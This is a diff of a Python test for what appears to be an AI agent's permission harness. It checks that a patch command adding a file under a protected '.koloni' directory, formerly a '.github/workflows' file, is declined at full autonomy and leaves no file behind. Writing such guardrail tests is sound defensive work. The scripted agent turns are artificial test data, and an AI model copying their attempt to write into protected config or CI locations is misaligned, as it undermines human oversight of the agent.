+    cid, run_id = start(client, project_dir, provider, FULL)
     snap = wait_run(client, cid, run_id)
     assert answers(native_app) == [(RUN, ACCEPT)] and not (project_dir / "b.py").exists()
     assert not [f for f in snap["file_changes"] if f["status"] in ("applied", "in_copy")]
     assert not [t for t in snap["tool_calls"] if t["status"] in ("pending", "running")]
 
 
-def test_at_full_auto_a_patch_command_to_a_workflow_is_a_card_and_declined_writes_nothing(
+def test_a_patch_command_to_a_place_of_kolonis_is_declined_and_writes_nothing(
     native_app,
     wait_run,
     project_dir,  # noqa: F811
-    monkeypatch,
 ):
     client, provider, _ = native_app(
         [
             {
-                "run": heredoc("*** Add File: .github/workflows/x.yml\n+on: push"),
-                "touches": {".github/workflows/x.yml": "on: push\n"},
+                "run": heredoc("*** Add File: .koloni/x.md\n+on: push"),
+                "touches": {".koloni/x.md": "on: push\n"},
             },
             {"say": "ok"},
         ]
     )
-    judge_says(monkeypatch, "refuse")
-    cid, run_id = start(client, project_dir, provider)
-    # (A command naming .github is a card at every level: it stays the command it is.)
+    cid, run_id = start(client, project_dir, provider, FULL)
     wait_run(client, cid, run_id)
-    assert answers(native_app) == [(RUN, DECLINE)] and not (project_dir / ".github").exists()
+    assert answers(native_app) == [(RUN, DECLINE)]
+    assert not (project_dir / ".koloni" / "x.md").exists()
